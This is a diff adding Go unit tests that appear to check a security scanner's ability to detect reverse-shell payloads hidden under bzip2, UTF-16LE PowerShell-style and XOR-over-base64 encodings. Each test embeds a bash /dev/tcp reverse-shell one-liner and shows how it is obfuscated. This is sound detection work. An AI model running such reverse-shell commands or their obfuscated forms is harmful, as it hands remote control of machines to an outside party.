@@ -363,3 +363,75 @@ func TestDecodeAndRescan_NestedChainsToDepth5(t *testing.T) {
 		t.Errorf("expected decode layer history >= 4, got %v", layers)
 	}
 }
+
+func TestDecodeAndRescan_Bzip2Payload(t *testing.T) {
+	cfg := config.NewDefaultConfig()
+	// base64(bzip2("#!/bin/bash\nbash -i >& /dev/tcp/198.51.100.7/4444 0>&1\n"))
+	b64 := "QlpoOTFBWSZTWciKH60AAARZgEAQaQPm4T5hTQAgAFRQAAAA0EU9QeIQ0wm1PUepKWATVYHUIJSbVaZuSac3te2Q5h2ZooFQXH1wYlABK98XckU4UJDIih+t"
+	data := []byte("installer=" + b64 + "\n")
+	m, layers := scanner.DecodeAndRescan(context.Background(), "/tmp/install.b64", data, nil, cfg, nil)
+	if m == nil {
+		t.Fatalf("expected a finding for the bzip2-wrapped reverse shell payload")
+	}
+	found := false
+	for _, l := range layers {
+		if l == "bzip2" {
+			found = true
+		}
+	}
+	if !found {
+		t.Errorf("expected 'bzip2' in decode layers, got: %v", layers)
+	}
+}
+
+func TestDecodeAndRescan_UTF16PowerShellPayload(t *testing.T) {
+	cfg := config.NewDefaultConfig()
+	// base64(UTF-16LE("bash -i >& /dev/tcp/203.0.113.5/4444 0>&1")) — the
+	// PowerShell -EncodedCommand shape: raw base64 decode is NUL-studded and
+	// unreadable; the utf16le transform must recover the shell one-liner.
+	inner := []byte("bash -i >& /dev/tcp/203.0.113.5/4444 0>&1")
+	enc := make([]byte, 0, len(inner)*2)
+	for _, b := range inner {
+		enc = append(enc, b, 0x00)
+	}
+	b64 := base64.StdEncoding.EncodeToString(enc)
+	data := []byte("powershell -enc " + b64)
+	m, layers := scanner.DecodeAndRescan(context.Background(), "/tmp/run.ps1.txt", data, nil, cfg, nil)
+	if m == nil {
+		t.Fatalf("expected a finding for the UTF-16LE encoded reverse shell")
+	}
+	found := false
+	for _, l := range layers {
+		if l == "utf16le" {
+			found = true
+		}
+	}
+	if !found {
+		t.Errorf("expected 'utf16le' in decode layers, got: %v", layers)
+	}
+}
+
+func TestDecodeAndRescan_XORPayload(t *testing.T) {
+	cfg := config.NewDefaultConfig()
+	payload := []byte("bash -i >& /dev/tcp/203.0.113.8/4444 0>&1 # reverse shell payload")
+	const xorKey = 0x5A
+	enc := make([]byte, len(payload))
+	for i, b := range payload {
+		enc[i] = b ^ xorKey
+	}
+	b64 := base64.StdEncoding.EncodeToString(enc)
+	data := []byte("stage=" + b64 + "\n")
+	m, layers := scanner.DecodeAndRescan(context.Background(), "/tmp/stage.b64", data, nil, cfg, nil)
+	if m == nil {
+		t.Fatalf("expected a finding for the XOR-obfuscated reverse shell")
+	}
+	found := false
+	for _, l := range layers {
+		if l == "base64/xor" {
+			found = true
+		}
+	}
+	if !found {
+		t.Errorf("expected 'base64/xor' in decode layers, got: %v", layers)
+	}
+}
